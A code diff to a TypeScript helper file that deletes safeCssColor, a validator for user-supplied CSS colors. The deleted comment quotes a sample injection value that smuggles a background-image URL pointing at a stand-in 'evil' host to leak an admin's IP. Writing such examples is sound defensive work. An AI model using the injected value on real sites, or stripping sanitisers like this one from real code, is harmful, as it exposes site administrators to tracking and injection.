@@ -127,19 +127,3 @@ export function safeIframeSrc(url: unknown): string {
   if (/^\/\//.test(trimmed)) return `https:${trimmed}`;
   return 'about:blank';
 }
-
-const CSS_COLOR_RE = /^(?:#[0-9a-f]{3,8}|rgba?\([^)]{0,80}\)|hsla?\([^)]{0,80}\)|[a-z]{3,20})$/i;
-
-/**
- * Validate a user-supplied CSS color before splicing it into an inline
- * `style="..."` attribute. Without this, a value like
- * `red; background-image: url(https://evil/track?id=1)` would let a
- * page-builder writer exfiltrate any admin's IP via a tracking pixel
- * the moment they preview the page.
- */
-export function safeCssColor(value: unknown, fallback: string): string {
-  if (typeof value !== 'string') return fallback;
-  const trimmed = value.trim();
-  if (trimmed.length === 0 || trimmed.length > 100) return fallback;
-  return CSS_COLOR_RE.test(trimmed) ? trimmed : fallback;
-}
